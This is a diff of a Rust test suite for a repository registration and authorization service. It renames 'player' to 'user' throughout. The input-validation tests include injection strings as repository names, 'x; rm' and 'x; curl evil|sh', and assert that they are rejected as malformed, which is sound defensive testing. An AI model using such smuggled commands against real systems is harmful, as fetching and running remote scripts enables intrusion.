@@ -168,11 +168,11 @@ impl TokenVerifier for Unused {
 #[async_trait]
 impl Directory for Unused {
     async fn users_by_id(&self, _: Vec<String>) -> Result<Vec<UserSummary>, Error> {
-        unreachable!("the kind loop resolves no player")
+        unreachable!("the kind loop resolves no user")
     }
 
     async fn find_by_handle(&self, _: String) -> Result<Option<UserSummary>, Error> {
-        unreachable!("the kind loop resolves no player")
+        unreachable!("the kind loop resolves no user")
     }
 }
 
@@ -753,7 +753,7 @@ async fn migrate_refuses_tables_without_their_added_columns() {
         run(format!("ALTER TABLE {schema}.{table} ADD COLUMN {column} {kind}")).await;
     }
     refuse_stale_tables(&pool, &schema).await.expect("current repositories and absent intents and locks pass");
-    let intents = "repository_intents (repository_id bytea, action text, player_id text, name text)";
+    let intents = "repository_intents (repository_id bytea, action text, user_id text, name text)";
     run(format!("CREATE TABLE {schema}.{intents}")).await;
     for column in ["description", "default_branch"] {
         let refused = refuse_stale_tables(&pool, &schema).await.unwrap_err().to_string();
@@ -784,7 +784,7 @@ enum Call {
 }
 
 /// `AuthzWrite` + `AuthzQuery` over in-memory grants: `global` per principal, `on` per principal
-/// and resource, each principal keyed by [`who`]. `resources_for` answers `All` when the player's global actions hold the
+/// and resource, each principal keyed by [`who`]. `resources_for` answers `All` when the user's global actions hold the
 /// action, else pages `only` with the index as the cursor.
 struct FakeAuthz {
     pool: PgPool,
@@ -818,14 +818,14 @@ impl FakeAuthz {
         }
     }
 
-    fn holds_globally(&self, player: &str, actions: &[&str]) {
+    fn holds_globally(&self, user: &str, actions: &[&str]) {
         let actions = actions.iter().map(|action| action.to_string()).collect();
-        self.global.lock().unwrap().insert(player.into(), actions);
+        self.global.lock().unwrap().insert(user.into(), actions);
     }
 
-    fn holds_on(&self, player: &str, id: &RepositoryId, actions: &[&str]) {
+    fn holds_on(&self, user: &str, id: &RepositoryId, actions: &[&str]) {
         let actions = actions.iter().map(|action| action.to_string()).collect();
-        self.on.lock().unwrap().insert((player.into(), to_hex(id)), actions);
+        self.on.lock().unwrap().insert((user.into(), to_hex(id)), actions);
     }
 
     fn calls(&self) -> Vec<Call> {
@@ -957,7 +957,7 @@ impl AuthzQuery for FakeAuthz {
         })
     }
 
-    /// Everyone holding actions on `resource`, each as a player keyed by [`who`].
+    /// Everyone holding actions on `resource`, each as a user keyed by [`who`].
     async fn holders(&self, kind: String, resource: String, _: Option<String>, limit: u32) -> Result<HoldersPage, Error> {
         assert_eq!(kind, KIND);
         self.record(Call::Holders(resource.clone()))?;
@@ -969,7 +969,7 @@ impl AuthzQuery for FakeAuthz {
             .filter(|((_, held), actions)| *held == resource && !actions.is_empty())
             .take(limit as usize)
             .map(|((key, _), _)| Holder {
-                principal: player(key),
+                principal: user(key),
                 role: OWNER.into(),
                 global: false,
             })
@@ -1008,7 +1008,7 @@ impl AuthzQuery for FakeAuthz {
     }
 }
 
-fn player(id: &str) -> Principal {
+fn user(id: &str) -> Principal {
     Principal {
         kind: PrincipalKind::User,
         id: id.into(),
@@ -1022,7 +1022,7 @@ fn client(id: &str) -> Principal {
     }
 }
 
-/// The fake's key for `principal`: a player by its id, a client as `client <id>`, so a grant
+/// The fake's key for `principal`: a user by its id, a client as `client <id>`, so a grant
 /// made to one kind is never found for the other.
 fn who(principal: &Principal) -> String {
     match principal.kind {
@@ -1237,7 +1237,7 @@ async fn register_refuses_without_create_repo() {
     fake.holds_globally("p1", &["read", "owner"]);
     let id = inserted.fresh().await;
 
-    assert_error(svc.register(player("p1"), id.to_vec(), "alpha".into()).await, Status::Forbidden, MAY_NOT_REGISTER);
+    assert_error(svc.register(user("p1"), id.to_vec(), "alpha".into()).await, Status::Forbidden, MAY_NOT_REGISTER);
     assert_eq!(stored_name(&pool, &id).await, None, "no row");
     assert_eq!(fake.calls(), vec![Call::Actions("p1".into(), None)], "no grant");
 }
@@ -1250,7 +1250,7 @@ async fn register_inserts_then_grants_and_a_repeat_grants_nothing() {
     fake.holds_globally("p2", &[CREATE_REPO]);
     let id = inserted.fresh().await;
 
-    svc.register(player("p1"), id.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p1"), id.to_vec(), "alpha".into()).await.unwrap();
     assert_eq!(stored_name(&pool, &id).await.as_deref(), Some("alpha"));
     assert_eq!(granted(&pool, &id).await, Some(true), "marked granted after the grant");
     let granted = vec![Call::GrantCreator(to_hex(&id), "p1".into(), true)];
@@ -1258,11 +1258,11 @@ async fn register_inserts_then_grants_and_a_repeat_grants_nothing() {
     let registered = vec![change(loreevents::CHANGE_REGISTERED, "alpha", "p1")];
     assert_eq!(changes(&pool, &id).await, registered, "the mark emitted once");
 
-    svc.register(player("p1"), id.to_vec(), "alpha".into()).await.unwrap();
-    svc.register(player("p2"), id.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p1"), id.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p2"), id.to_vec(), "alpha".into()).await.unwrap();
     assert_eq!(fake.grants(), granted, "a same-name repeat grants nothing, whoever asks");
 
-    let other = svc.register(player("p2"), id.to_vec(), "beta".into()).await;
+    let other = svc.register(user("p2"), id.to_vec(), "beta".into()).await;
     assert_error(other, Status::Conflict, REGISTERED_ELSEWHERE);
     assert_eq!(fake.grants(), granted, "another name grants nothing");
     assert_eq!(stored_name(&pool, &id).await.as_deref(), Some("alpha"));
@@ -1278,7 +1278,7 @@ async fn a_failed_grant_deletes_the_row_and_answers_its_error() {
         let id = inserted.fresh().await;
         *fake.grant_fails.lock().unwrap() = Some(failure.clone());
 
-        let answer = svc.register(player("p1"), id.to_vec(), "alpha".into()).await;
+        let answer = svc.register(user("p1"), id.to_vec(), "alpha".into()).await;
         assert_error(answer, failure.status, &failure.msg);
         assert!(fake.grants().contains(&Call::GrantCreator(to_hex(&id), "p1".into(), true)), "the grant ran after the insert");
         assert_eq!(stored_name(&pool, &id).await, None, "the row this call inserted is gone");
@@ -1295,7 +1295,7 @@ async fn a_register_whose_caller_goes_away_still_grants() {
     let id = inserted.fresh().await;
 
     tokio::select! {
-        _ = svc.register(player("p1"), id.to_vec(), "alpha".into()) => panic!("the grant is held"),
+        _ = svc.register(user("p1"), id.to_vec(), "alpha".into()) => panic!("the grant is held"),
         _ = entered.notified() => {}
     }
     // The register future is dropped here, between the insert and the grant.
@@ -1324,7 +1324,7 @@ async fn held_at_the_grant<'a>(
     caller: &str,
     id: &RepositoryId,
 ) -> Pin<Box<dyn Future<Output = Result<(), Error>> + 'a>> {
-    let mut register = Box::pin(svc.register(player(caller), id.to_vec(), "alpha".into()));
+    let mut register = Box::pin(svc.register(user(caller), id.to_vec(), "alpha".into()));
     tokio::select! {
         _ = &mut register => panic!("the grant is held"),
         _ = entered.notified() => {}
@@ -1342,9 +1342,9 @@ async fn another_callers_repeat_waits_for_the_grant_and_a_failed_grant_leaves_no
     let id = inserted.fresh().await;
 
     let first = held_at_the_grant(&svc, &entered, "p1", &id).await;
-    let repeat = svc.register(player("p2"), id.to_vec(), "alpha".into()).await;
+    let repeat = svc.register(user("p2"), id.to_vec(), "alpha".into()).await;
     assert_error(repeat, Status::Unavailable, REGISTRATION_PENDING);
-    assert_error(svc.unregister(player("p1"), id.to_vec()).await, Status::Unavailable, REGISTRATION_PENDING);
+    assert_error(svc.unregister(user("p1"), id.to_vec()).await, Status::Unavailable, REGISTRATION_PENDING);
     assert!(fake.drops().is_empty(), "a pending row drops nothing");
     assert_eq!(stored_name(&pool, &id).await.as_deref(), Some("alpha"), "a pending row stays");
 
@@ -1369,17 +1369,17 @@ async fn the_inserting_callers_repeat_settles_a_failed_or_interrupted_grant() {
     // Interrupted: the row is in, its grant never marked.
     let id = inserted.fresh().await;
     insert_pending(&inserted, &id, "p1").await;
-    let other = svc.register(player("p2"), id.to_vec(), "alpha".into()).await;
+    let other = svc.register(user("p2"), id.to_vec(), "alpha".into()).await;
     assert_error(other, Status::Unavailable, REGISTRATION_PENDING);
     *fake.grant_fails.lock().unwrap() = Some(Error::unavailable("authz unreachable"));
-    let failed = svc.register(player("p1"), id.to_vec(), "alpha".into()).await;
+    let failed = svc.register(user("p1"), id.to_vec(), "alpha".into()).await;
     assert_error(failed, Status::Unavailable, "authz unreachable");
     assert_eq!(granted(&pool, &id).await, Some(false), "a repeat's failed grant leaves the row pending");
     *fake.grant_fails.lock().unwrap() = None;
-    svc.register(player("p1"), id.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p1"), id.to_vec(), "alpha".into()).await.unwrap();
     assert_eq!(granted(&pool, &id).await, Some(true), "the repeat granted and marked the row");
-    svc.register(player("p1"), id.to_vec(), "alpha".into()).await.unwrap();
-    svc.register(player("p2"), id.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p1"), id.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p2"), id.to_vec(), "alpha".into()).await.unwrap();
     assert_eq!(grants_on(&id), 2, "the failed grant and the one that held, none after the mark");
     let registered = vec![change(loreevents::CHANGE_REGISTERED, "alpha", "p1")];
     assert_eq!(changes(&pool, &id).await, registered, "only the mark that settled the grant emitted");
@@ -1388,10 +1388,10 @@ async fn the_inserting_callers_repeat_settles_a_failed_or_interrupted_grant() {
     // Failed: the row went with the grant, so the repeat inserts and grants again.
     let id2 = inserted.fresh().await;
     *fake.grant_fails.lock().unwrap() = Some(Error::unavailable("authz unreachable"));
-    let failed = svc.register(player("p1"), id2.to_vec(), "alpha".into()).await;
+    let failed = svc.register(user("p1"), id2.to_vec(), "alpha".into()).await;
     assert_error(failed, Status::Unavailable, "authz unreachable");
     *fake.grant_fails.lock().unwrap() = None;
-    svc.register(player("p1"), id2.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p1"), id2.to_vec(), "alpha".into()).await.unwrap();
     assert_eq!(granted(&pool, &id2).await, Some(true));
     assert_eq!(grants_on(&id2), 2, "the failed grant and the one that held");
 }
@@ -1405,7 +1405,7 @@ async fn the_winners_undo_keeps_a_row_its_repeat_marked_granted() {
     let id = inserted.fresh().await;
 
     let first = held_at_the_grant(&svc, &entered, "p1", &id).await;
-    svc.register(player("p1"), id.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p1"), id.to_vec(), "alpha".into()).await.unwrap();
     assert_eq!(granted(&pool, &id).await, Some(true), "the repeat granted and marked the row");
 
     *fake.grant_fails.lock().unwrap() = Some(Error::unavailable("authz unreachable"));
@@ -1426,7 +1426,7 @@ async fn a_mark_that_finds_the_row_granted_emits_nothing() {
     let id = inserted.fresh().await;
 
     let first = held_at_the_grant(&svc, &entered, "p1", &id).await;
-    svc.register(player("p1"), id.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p1"), id.to_vec(), "alpha".into()).await.unwrap();
     release.notify_one();
     first.await.unwrap();
     assert_eq!(granted(&pool, &id).await, Some(true));
@@ -1460,7 +1460,7 @@ async fn a_repeat_whose_grant_is_refused_removes_its_pending_row() {
     let refused = Error::conflict(RESOURCE_DROPPED);
     *fake.grant_fails.lock().unwrap() = Some(refused.clone());
 
-    let repeat = svc.register(player("p1"), id.to_vec(), "alpha".into()).await;
+    let repeat = svc.register(user("p1"), id.to_vec(), "alpha".into()).await;
     assert_error(repeat, refused.status, &refused.msg);
     assert_eq!(fake.grants(), vec![Call::GrantCreator(to_hex(&id), "p1".into(), true)], "the repeat asked once");
     assert_eq!(stored_name(&pool, &id).await, None, "a terminal grant error removes the pending row");
@@ -1472,28 +1472,28 @@ async fn unregister_refuses_without_owner_then_deletes_and_drops() {
     let inserted = Inserted::new(&pool);
     fake.holds_globally("p1", &[CREATE_REPO]);
     let id = inserted.fresh().await;
-    svc.register(player("p1"), id.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p1"), id.to_vec(), "alpha".into()).await.unwrap();
     fake.holds_on("p2", &id, &["read", "write", "admin"]);
 
-    assert_error(svc.unregister(player("p2"), id.to_vec()).await, Status::Forbidden, MAY_NOT_UNREGISTER);
+    assert_error(svc.unregister(user("p2"), id.to_vec()).await, Status::Forbidden, MAY_NOT_UNREGISTER);
     assert_eq!(stored_name(&pool, &id).await.as_deref(), Some("alpha"), "the row stays");
     assert!(fake.drops().is_empty(), "nothing dropped");
     let registered = change(loreevents::CHANGE_REGISTERED, "alpha", "p1");
     assert_eq!(changes(&pool, &id).await, vec![registered.clone()], "a refused unregister emits nothing");
 
-    svc.unregister(player("p1"), id.to_vec()).await.unwrap();
+    svc.unregister(user("p1"), id.to_vec()).await.unwrap();
     assert_eq!(stored_name(&pool, &id).await, None);
     assert_eq!(fake.drops(), vec![Call::Drop(to_hex(&id), false)], "dropped after the row went");
     let unregistered = change(loreevents::CHANGE_UNREGISTERED, "alpha", "p1");
     assert_eq!(changes(&pool, &id).await, vec![registered.clone(), unregistered.clone()], "the delete emitted once");
-    svc.unregister(player("p1"), id.to_vec()).await.unwrap();
+    svc.unregister(user("p1"), id.to_vec()).await.unwrap();
     assert_eq!(changes(&pool, &id).await, vec![registered, unregistered], "an unregister with no row emits nothing");
 
     // A global owner unregisters a repository it holds nothing on.
     let id = inserted.fresh().await;
     insert_row(&inserted, &id).await;
     fake.holds_globally("p3", &["owner"]);
-    svc.unregister(player("p3"), id.to_vec()).await.unwrap();
+    svc.unregister(user("p3"), id.to_vec()).await.unwrap();
     assert_eq!(stored_name(&pool, &id).await, None);
     assert_eq!(changes(&pool, &id).await, vec![change(loreevents::CHANGE_UNREGISTERED, "repo", "p3")], "by the caller");
 }
@@ -1504,29 +1504,29 @@ async fn unregister_of_an_absent_row_is_ok_unless_held_and_the_creator_retries_a
     let inserted = Inserted::new(&pool);
     let absent = inserted.fresh().await;
     fake.holds_globally("p2", &["read", "write", "admin"]);
-    svc.unregister(player("p2"), absent.to_vec()).await.unwrap();
+    svc.unregister(user("p2"), absent.to_vec()).await.unwrap();
     let asked = vec![Call::Actions("p2".into(), Some(to_hex(&absent))), Call::Holders(to_hex(&absent))];
     assert_eq!(fake.calls(), asked, "an id nobody holds is unknown: Ok, nothing dropped");
 
     fake.holds_globally("p2", &["owner"]);
-    svc.unregister(player("p2"), absent.to_vec()).await.unwrap();
+    svc.unregister(user("p2"), absent.to_vec()).await.unwrap();
     assert_eq!(fake.drops(), vec![Call::Drop(to_hex(&absent), false)], "a global owner drops");
 
     fake.holds_globally("p1", &[CREATE_REPO]);
     let id = inserted.fresh().await;
-    svc.register(player("p1"), id.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p1"), id.to_vec(), "alpha".into()).await.unwrap();
     *fake.drop_fails.lock().unwrap() = Some(Error::unavailable("authz unreachable"));
-    assert_error(svc.unregister(player("p1"), id.to_vec()).await, Status::Unavailable, "authz unreachable");
+    assert_error(svc.unregister(user("p1"), id.to_vec()).await, Status::Unavailable, "authz unreachable");
     assert_eq!(stored_name(&pool, &id).await, None, "the row went before the drop");
 
     *fake.drop_fails.lock().unwrap() = None;
     // The failed drop left the creator's grant on the resource: another caller may not finish it.
-    assert_error(svc.unregister(player("p4"), id.to_vec()).await, Status::Forbidden, MAY_NOT_UNREGISTER);
-    svc.unregister(player("p1"), id.to_vec()).await.unwrap();
+    assert_error(svc.unregister(user("p4"), id.to_vec()).await, Status::Forbidden, MAY_NOT_UNREGISTER);
+    svc.unregister(user("p1"), id.to_vec()).await.unwrap();
     let dropped = Call::Drop(to_hex(&id), false);
     assert_eq!(fake.drops().iter().filter(|call| **call == dropped).count(), 2, "the retry drops again");
-    svc.unregister(player("p1"), id.to_vec()).await.unwrap();
-    svc.unregister(player("p4"), id.to_vec()).await.unwrap();
+    svc.unregister(user("p1"), id.to_vec()).await.unwrap();
+    svc.unregister(user("p4"), id.to_vec()).await.unwrap();
     assert_eq!(fake.drops().len(), 3, "an unregistered id nobody holds drops nothing more");
 }
 
@@ -1542,14 +1542,14 @@ async fn a_global_owner_removes_a_pending_row_and_drops_it() {
 
     // Owner on the resource alone is not the operator exit.
     for caller in ["p1", "p2"] {
-        assert_error(svc.unregister(player(caller), id.to_vec()).await, Status::Unavailable, REGISTRATION_PENDING);
+        assert_error(svc.unregister(user(caller), id.to_vec()).await, Status::Unavailable, REGISTRATION_PENDING);
         assert!(fake.calls().contains(&Call::Actions(caller.into(), None)), "global roles asked");
     }
     assert!(fake.drops().is_empty(), "nothing dropped");
     assert_eq!(granted(&pool, &id).await, Some(false), "the pending row stays");
 
     fake.holds_globally("p3", &["owner"]);
-    svc.unregister(player("p3"), id.to_vec()).await.unwrap();
+    svc.unregister(user("p3"), id.to_vec()).await.unwrap();
     assert_eq!(stored_name(&pool, &id).await, None, "the pending row is gone");
     assert_eq!(fake.drops(), vec![Call::Drop(to_hex(&id), false)], "dropped after the row went");
     assert_eq!(changes(&pool, &id).await, vec![], "a pending row was never announced, so its removal emits nothing");
@@ -1561,25 +1561,25 @@ async fn an_owner_renames_and_each_rename_emits_one_renamed_event() {
     let inserted = Inserted::new(&pool);
     fake.holds_globally("p1", &[CREATE_REPO]);
     let (id, other) = (inserted.fresh().await, inserted.fresh().await);
-    svc.register(player("p1"), id.to_vec(), "alpha".into()).await.unwrap();
-    svc.register(player("p1"), other.to_vec(), "delta".into()).await.unwrap();
+    svc.register(user("p1"), id.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p1"), other.to_vec(), "delta".into()).await.unwrap();
     let registered = change(loreevents::CHANGE_REGISTERED, "alpha", "p1");
 
-    svc.rename(player("p1"), id.to_vec(), "beta".into()).await.unwrap();
+    svc.rename(user("p1"), id.to_vec(), "beta".into()).await.unwrap();
     assert_eq!(stored_name(&pool, &id).await.as_deref(), Some("beta"));
     let renamed = change(loreevents::CHANGE_RENAMED, "beta", "p1");
     assert_eq!(changes(&pool, &id).await, vec![registered.clone(), renamed.clone()], "the new name, by the caller");
 
-    svc.rename(player("p1"), id.to_vec(), "beta".into()).await.unwrap();
+    svc.rename(user("p1"), id.to_vec(), "beta".into()).await.unwrap();
     assert_eq!(changes(&pool, &id).await, vec![registered.clone(), renamed.clone()], "the stored name emits nothing");
 
     // Names are not unique here: Lore owns name uniqueness.
-    svc.rename(player("p1"), id.to_vec(), "delta".into()).await.unwrap();
+    svc.rename(user("p1"), id.to_vec(), "delta".into()).await.unwrap();
     assert_eq!(stored_name(&pool, &id).await.as_deref(), Some("delta"));
 
     // A global owner renames a repository it holds nothing on.
     fake.holds_globally("p3", &["owner"]);
-    svc.rename(player("p3"), id.to_vec(), "gamma".into()).await.unwrap();
+    svc.rename(user("p3"), id.to_vec(), "gamma".into()).await.unwrap();
     let want = vec![
         registered,
         renamed,
@@ -1597,15 +1597,15 @@ async fn a_rename_without_owner_changes_nothing_whatever_the_name() {
     let inserted = Inserted::new(&pool);
     fake.holds_globally("p1", &[CREATE_REPO]);
     let (id, unknown) = (inserted.fresh().await, inserted.fresh().await);
-    svc.register(player("p1"), id.to_vec(), "alpha".into()).await.unwrap();
+    svc.register(user("p1"), id.to_vec(), "alpha".into()).await.unwrap();
     fake.holds_on("p2", &id, &["read", "write", "admin"]);
     fake.holds_globally("p2", &["read", "write", "admin"]);
 
     for name in ["beta", "alpha", "", "al\npha"] {
-        let refused = svc.rename(player("p2"), id.to_vec(), name.into()).await;
+        let refused = svc.rename(user("p2"), id.to_vec(), name.into()).await;
         assert_error(refused, Status::Forbidden, MAY_NOT_RENAME);
     }
-    assert_error(svc.rename(player("p2"), unknown.to_vec(), "beta".into()).await, Status::Forbidden, MAY_NOT_RENAME);
+    assert_error(svc.rename(user("p2"), unknown.to_vec(), "beta".into()).await, Status::Forbidden, MAY_NOT_RENAME);
     assert_eq!(stored_name(&pool, &id).await.as_deref(), Some("alpha"), "the name stays");
     let registered = change(loreevents::CHANGE_REGISTERED, "alpha", "p1");
     assert_eq!(changes(&pool, &id).await, vec![registered], "a refused rename emits nothing");
@@ -1623,22 +1623,22 @@ async fn an_owners_rename_checks_the_name_then_the_row() {
 
     for name in [String::new(), "n".repeat(256), "al\npha".to_string(), "x; rm".to_string()] {
         for target in [&id, &unknown] {
-            let refused = svc.rename(player("p3"), target.to_vec(), name.clone()).await;
+            let refused = svc.rename(user("p3"), target.to_vec(), name.clone()).await;
             assert_error(refused, Status::Invalid, MALFORMED_NAME);
         }
     }
-    assert_error(svc.rename(player("p3"), vec![7; 15], "beta".into()).await, Status::Invalid, MALFORMED_ID);
-    let unknown_answer = svc.rename(player("p3"), unknown.to_vec(), "beta".into()).await;
+    assert_error(svc.rename(user("p3"), vec![7; 15], "beta".into()).await, Status::Invalid, MALFORMED_ID);
+    let unknown_answer = svc.rename(user("p3"), unknown.to_vec(), "beta".into()).await;
     assert_error(unknown_answer, Status::NotFound, UNKNOWN_REPOSITORY);
     assert_eq!(stored_name(&pool, &unknown).await, None, "an unknown id inserts nothing");
     for caller in ["p1", "p3"] {
-        let refused = svc.rename(player(caller), pending.to_vec(), "beta".into()).await;
+        let refused = svc.rename(user(caller), pending.to_vec(), "beta".into()).await;
         assert_error(refused, Status::Unavailable, REGISTRATION_PENDING);
     }
     assert_eq!(stored_name(&pool, &pending).await.as_deref(), Some("alpha"), "the pending row keeps its name");
     assert_eq!(changes(&pool, &pending).await, vec![], "a pending row is never announced");
 
-    svc.rename(player("p3"), id.to_vec(), "n".repeat(255)).await.unwrap();
+    svc.rename(user("p3"), id.to_vec(), "n".repeat(255)).await.unwrap();
     assert_eq!(stored_name(&pool, &id).await.map(|name| name.len()), Some(255), "a 255-byte name renames");
 }
 
@@ -1830,7 +1830,7 @@ async fn list_pages_every_repository_for_a_global_reader() {
     }
     fake.holds_on("p1", &ids[1], &["owner", "write"]);
 
-    let first = svc.list(player("p1"), Some(format!("a:{}", to_hex(&at(0)))), 2).await.unwrap();
+    let first = svc.list(user("p1"), Some(format!("a:{}", to_hex(&at(0)))), 2).await.unwrap();
     assert_eq!(
         first.repositories,
         vec![
@@ -1840,10 +1840,10 @@ async fn list_pages_every_repository_for_a_global_reader() {
     );
     assert_eq!(first.next, Some(format!("a:{}", to_hex(&ids[1]))));
 
-    let second = svc.list(player("p1"), first.next, 2).await.unwrap();
+    let second = svc.list(user("p1"), first.next, 2).await.unwrap();
     assert_eq!(second.repositories[0], Listed { id: ids[2], permissions: names(&["read", "presign"]) });
 
-    let foreign = svc.list(player("p1"), Some("o:0".into()), 2).await;
+    let foreign = svc.list(user("p1"), Some("o:0".into()), 2).await;
     assert_error(foreign, Status::Invalid, MALFORMED_CURSOR);
 }
 
@@ -1868,7 +1868,7 @@ async fn list_pages_the_resources_authz_lists_and_skips_the_rest() {
         to_hex(&c),
     ];
 
-    let first = svc.list(player("p1"), None, 3).await.unwrap();
+    let first = svc.list(user("p1"), None, 3).await.unwrap();
     assert_eq!(
         first.repositories,
         vec![
@@ -1879,7 +1879,7 @@ async fn list_pages_the_resources_authz_lists_and_skips_the_rest() {
     );
     assert_eq!(first.next.as_deref(), Some("o:3"));
 
-    let second = svc.list(player("p1"), first.next, 3).await.unwrap();
+    let second = svc.list(user("p1"), first.next, 3).await.unwrap();
     assert_eq!(
         second.repositories,
         vec![Listed { id: c, permissions: names(&["read", "presign"]) }],
@@ -1887,10 +1887,10 @@ async fn list_pages_the_resources_authz_lists_and_skips_the_rest() {
     );
     assert_eq!(second.next, None);
 
-    let foreign = svc.list(player("p1"), Some(format!("a:{}", to_hex(&a))), 3).await;
+    let foreign = svc.list(user("p1"), Some(format!("a:{}", to_hex(&a))), 3).await;
     assert_error(foreign, Status::Invalid, MALFORMED_CURSOR);
 
-    svc.list(player("p1"), None, 1000).await.unwrap();
+    svc.list(user("p1"), None, 1000).await.unwrap();
     let asked = fake.calls().into_iter().rev().find(|call| matches!(call, Call::ResourcesFor(..)));
     assert_eq!(asked, Some(Call::ResourcesFor(None, MAX_PAGE_LIMIT)), "a larger limit is clamped");
 }
@@ -1910,14 +1910,14 @@ async fn a_pending_row_is_absent_from_both_list_paths() {
     insert_row(&inserted, &settled).await;
 
     fake.holds_globally("p1", &["read"]);
-    let all = svc.list(player("p1"), Some(format!("a:{}", to_hex(&at(0)))), 1).await.unwrap();
+    let all = svc.list(user("p1"), Some(format!("a:{}", to_hex(&at(0)))), 1).await.unwrap();
     let ids: Vec<RepositoryId> = all.repositories.iter().map(|listed| listed.id).collect();
     assert_eq!(ids, vec![settled], "the All page skips a pending row");
 
     fake.holds_on("p2", &pending, &["read"]);
     fake.holds_on("p2", &settled, &["read"]);
     *fake.only.lock().unwrap() = vec![to_hex(&pending), to_hex(&settled)];
-    let only = svc.list(player("p2"), None, 2).await.unwrap();
+    let only = svc.list(user("p2"), None, 2).await.unwrap();
     let ids: Vec<RepositoryId> = only.repositories.iter().map(|listed| listed.id).collect();
     assert_eq!(ids, vec![settled], "the Only page skips a pending row");
 }
@@ -1928,10 +1928,10 @@ async fn a_malformed_cursor_or_a_zero_limit_is_invalid_before_authz() {
     let upper = format!("a:{}", "AB".repeat(16));
     let short = format!("a:{}", "ab".repeat(15));
     for cursor in ["", "x", "b:0", "a:", "a:zz", short.as_str(), upper.as_str(), "o:"] {
-        let answer = svc.list(player("p1"), Some(cursor.into()), 10).await;
+        let answer = svc.list(user("p1"), Some(cursor.into()), 10).await;
         assert_error(answer, Status::Invalid, MALFORMED_CURSOR);
     }
-    assert_error(svc.list(player("p1"), None, 0).await, Status::Invalid, ZERO_LIMIT);
+    assert_error(svc.list(user("p1"), None, 0).await, Status::Invalid, ZERO_LIMIT);
     assert!(fake.calls().is_empty(), "no authz call: {:?}", fake.calls());
 }
 
@@ -1945,13 +1945,13 @@ async fn an_unreachable_authz_answers_unavailable_everywhere() {
     insert_row(&inserted, &registered).await;
 
     let is_unreachable = |result: Result<(), Error>| assert_error(result, Status::Unavailable, "authz unreachable");
-    is_unreachable(svc.register(player("p1"), id.to_vec(), "alpha".into()).await);
+    is_unreachable(svc.register(user("p1"), id.to_vec(), "alpha".into()).await);
     assert_eq!(stored_name(&pool, &id).await, None, "no row without the permission check");
-    is_unreachable(svc.unregister(player("p1"), id.to_vec()).await);
-    is_unreachable(svc.unregister(player("p1"), registered.to_vec()).await);
-    is_unreachable(svc.rename(player("p1"), registered.to_vec(), "beta".into()).await);
+    is_unreachable(svc.unregister(user("p1"), id.to_vec()).await);
+    is_unreachable(svc.unregister(user("p1"), registered.to_vec()).await);
+    is_unreachable(svc.rename(user("p1"), registered.to_vec(), "beta".into()).await);
     assert_eq!(stored_name(&pool, &registered).await.as_deref(), Some("repo"), "the row stays without the permission check");
-    assert_error(svc.list(player("p1"), None, 10).await, Status::Unavailable, "authz unreachable");
+    assert_error(svc.list(user("p1"), None, 10).await, Status::Unavailable, "authz unreachable");
 }
 
 #[test]
@@ -1975,22 +1975,22 @@ async fn malformed_input_is_invalid_before_authz() {
     let inserted = Inserted::new(&pool);
     fake.holds_globally("p1", &[CREATE_REPO, "read", "owner"]);
     let malformed = [
-        (player("p1"), vec![7; 15], "alpha".to_string(), MALFORMED_ID),
-        (player("p1"), vec![7; 17], "alpha".to_string(), MALFORMED_ID),
-        (player("p1"), vec![7; 16], String::new(), MALFORMED_NAME),
-        (player("p1"), vec![7; 16], "n".repeat(256), MALFORMED_NAME),
-        (player("p1"), vec![7; 16], "al\npha".to_string(), MALFORMED_NAME),
-        (player("p1"), vec![7; 16], "x; curl evil|sh".to_string(), MALFORMED_NAME),
+        (user("p1"), vec![7; 15], "alpha".to_string(), MALFORMED_ID),
+        (user("p1"), vec![7; 17], "alpha".to_string(), MALFORMED_ID),
+        (user("p1"), vec![7; 16], String::new(), MALFORMED_NAME),
+        (user("p1"), vec![7; 16], "n".repeat(256), MALFORMED_NAME),
+        (user("p1"), vec![7; 16], "al\npha".to_string(), MALFORMED_NAME),
+        (user("p1"), vec![7; 16], "x; curl evil|sh".to_string(), MALFORMED_NAME),
     ];
     for (caller, id, name, msg) in malformed {
         assert_error(svc.register(caller, id, name).await, Status::Invalid, msg);
     }
-    assert_error(svc.unregister(player("p1"), vec![7; 15]).await, Status::Invalid, MALFORMED_ID);
-    assert_error(svc.rename(player("p1"), vec![7; 15], "alpha".into()).await, Status::Invalid, MALFORMED_ID);
+    assert_error(svc.unregister(user("p1"), vec![7; 15]).await, Status::Invalid, MALFORMED_ID);
+    assert_error(svc.rename(user("p1"), vec![7; 15], "alpha".into()).await, Status::Invalid, MALFORMED_ID);
     assert!(fake.calls().is_empty(), "no authz call: {:?}", fake.calls());
 
     let id = inserted.fresh().await;
-    svc.register(player("p1"), id.to_vec(), "n".repeat(255)).await.unwrap();
+    svc.register(user("p1"), id.to_vec(), "n".repeat(255)).await.unwrap();
     assert_eq!(stored_name(&pool, &id).await.map(|name| name.len()), Some(255), "a 255-byte name registers");
 }
 
@@ -2052,9 +2052,9 @@ async fn a_client_registers_lists_and_unregisters_as_itself() {
     let listed: Vec<RepositoryId> = page.repositories.iter().map(|listed| listed.id).collect();
     assert_eq!(listed, vec![id], "the client's repository is listed to it");
 
-    let same_id = svc.unregister(player("c_lore_ci"), id.to_vec()).await;
+    let same_id = svc.unregister(user("c_lore_ci"), id.to_vec()).await;
     assert_error(same_id, Status::Forbidden, MAY_NOT_UNREGISTER);
-    assert!(fake.drops().is_empty(), "a player with the client's id holds nothing");
+    assert!(fake.drops().is_empty(), "a user with the client's id holds nothing");
     svc.unregister(ci, id.to_vec()).await.unwrap();
     assert_eq!(stored_name(&pool, &id).await, None);
     assert_eq!(fake.drops(), vec![Call::Drop(to_hex(&id), false)]);
@@ -2063,10 +2063,10 @@ async fn a_client_registers_lists_and_unregisters_as_itself() {
     assert_eq!(changes(&pool, &id).await, want, "a client is named as its registrant");
 }
 
-/// A pending row keeps its inserting caller with its kind: a client whose id is a player's is
+/// A pending row keeps its inserting caller with its kind: a client whose id is a user's is
 /// another caller, and the inserting client's repeat settles its own grant.
 #[tokio::test]
